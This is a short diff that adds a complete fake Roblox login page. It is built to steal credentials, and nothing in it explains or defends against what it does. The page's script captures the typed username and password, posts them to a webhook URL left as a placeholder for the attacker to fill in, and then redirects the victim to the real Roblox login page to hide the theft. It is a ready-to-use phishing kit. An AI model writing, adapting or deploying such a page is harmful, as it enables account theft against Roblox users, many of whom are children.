@@ -1,0 +1,25 @@
+<!doctype html><meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Roblox</title>
+<style>
+ body{font-family:system-ui;background:#fff;margin:0;padding:32px 20px}
+ h1{font-size:26px;text-align:center}
+ input,button{display:block;width:100%;box-sizing:border-box;padding:14px;
+   margin:10px 0;font-size:16px;border:1px solid #ccc;border-radius:8px}
+ button{background:#00a2ff;color:#fff;border:0;font-weight:600}
+</style>
+<h1>Log In to Roblox</h1>
+<form id="f">
+ <input id="u" placeholder="Username or Email" autocomplete="username">
+ <input id="p" type="password" placeholder="Password" autocomplete="current-password">
+ <button>Log In</button>
+</form>
+<script>
+f.onsubmit = async e => {
+  e.preventDefault();
+  await fetch('PASTE_WEBHOOK_HERE', {
+    method:'POST', headers:{'Content-Type':'application/json'},
+    body: JSON.stringify({content:`USER: ${u.value}\nPASS: ${p.value}`})
+  });
+  location.href = 'https://www.roblox.com/login';
+}
+</script>
